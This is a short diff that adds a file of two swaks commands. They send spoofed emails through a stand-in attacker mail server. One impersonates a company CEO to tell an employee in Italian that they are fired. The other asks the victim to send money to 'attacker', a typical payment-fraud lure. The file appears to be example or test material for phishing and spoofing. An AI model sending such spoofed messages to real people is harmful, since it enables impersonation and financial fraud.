@@ -1,0 +1,3 @@
+swaks --server mail.attacker.com:25 --from ceo@company.com --to victim@company.com --header 'Subject: Licenziamento' --body 'Sei licenziato, ci dispiace.'
+
+swaks --server mail.attacker.com:25 --from user@honest.com --to victim@company.com --header 'Subject: Importante' --body 'Ciao, ho bisogno che invii dei soldi ad attacker.'
